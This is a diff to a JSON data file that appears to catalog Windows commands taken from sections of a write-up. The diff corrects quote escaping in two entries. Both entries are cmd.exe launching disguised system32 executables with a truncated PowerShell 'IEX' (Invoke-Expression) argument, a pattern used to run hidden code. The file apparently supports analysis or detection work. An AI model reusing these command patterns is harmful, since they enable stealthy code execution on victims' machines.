@@ -16,7 +16,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "cmd.exe /C C:\\Windows\\system32\\engine.exe -c \\\"\\\"IEX",
+   "raw": "cmd.exe /C C:\\Windows\\system32\\engine.exe -c \"\"IEX",
    "program": "cmd.exe",
    "section": "Recap"
   },
@@ -29,7 +29,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "cmd.exe /C C:\\Windows\\system32\\processor.exe -c \\\"\\\"IEX",
+   "raw": "cmd.exe /C C:\\Windows\\system32\\processor.exe -c \"\"IEX",
    "program": "cmd.exe",
    "section": "Fool Me Once…"
   },
